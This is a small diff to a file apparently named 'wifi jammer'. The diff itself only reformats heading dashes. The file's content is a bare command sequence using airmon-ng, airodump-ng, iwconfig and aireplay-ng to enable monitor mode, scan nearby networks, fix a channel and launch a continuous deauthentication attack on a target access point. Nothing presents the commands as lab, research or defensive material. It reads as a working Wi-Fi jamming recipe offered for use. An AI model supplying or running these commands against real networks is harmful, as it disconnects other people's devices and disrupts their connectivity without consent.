@@ -17,19 +17,19 @@ wifi jammer
 
 sudo airmon-ng check kill
 
--monitor mode
+- monitor mode
 
 sudo airmon-ng start wlan number 
 
--nearby network
+- nearby network
 
 sudo airodump-ng wlan number 
 
--lock wifi
+- lock wifi
 
 sudo iwconfig wlan number  channel number
 
--deauth attack
+- deauth attack
 
 sudo aireplay-ng --deauth 0 -a bssid wlan number
 
